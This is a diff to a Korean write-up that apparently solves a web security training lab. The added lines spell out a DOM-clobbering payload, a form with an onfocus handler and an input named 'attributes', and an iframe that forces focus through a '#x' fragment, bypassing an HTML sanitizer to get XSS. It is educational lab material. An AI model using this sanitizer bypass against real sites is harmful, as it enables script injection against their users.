@@ -12,8 +12,23 @@ HTML 필터(DOMPurify 등)를 DOM 속성 clobbering으로 우회해 XSS.
 
 ## 풀이
 
-form/속성 clobbering으로 새니타이저가 참조하는 속성을 덮어쓴다.
+필터 라이브러리가 `attributes` 프로퍼티를 이용해 속성을 걸러낸다. 그런데 `attributes` 자체를 clobbering하면 `length`가 undefined가 되어 필터가 무력화되고, 원하는 속성을 form 요소에 주입할 수 있다.
+
+1. 블로그 글에 댓글로 다음 HTML을 올린다(`onfocus`로 `print()` 밀반입):
+
+```html
+<form id=x tabindex=0 onfocus=print()><input id=attributes>
+```
+
+2. 익스플로잇 서버 body에 iframe을 추가해 500ms 뒤 `#x` 프래그먼트를 붙인다:
+
+```html
+<iframe src=https://YOUR-LAB-ID.web-security-academy.net/post?postId=3 onload="setTimeout(()=>this.src=this.src+'#x',500)">
+```
+
+3. 전달하면 페이지 로드 후 `#x`로 인해 `id=x` 요소(우리 form)에 포커스가 가고 `onfocus`의 `print()`가 실행된다. 지연은 주입 댓글이 먼저 로드되게 하기 위함이다.
 
 ## 포인트
 
-- 고급 랩. 사용 중인 필터와 clobbering 대상 속성을 소스에서 파악해야 한다.
+- `<input id=attributes>`로 form의 `attributes` 프로퍼티를 clobbering → 필터의 `attributes.length` 참조가 깨져 속성 검사가 무력화.
+- 프래그먼트(`#x`)로 해당 요소에 포커스를 강제해 `onfocus` 핸들러를 트리거.
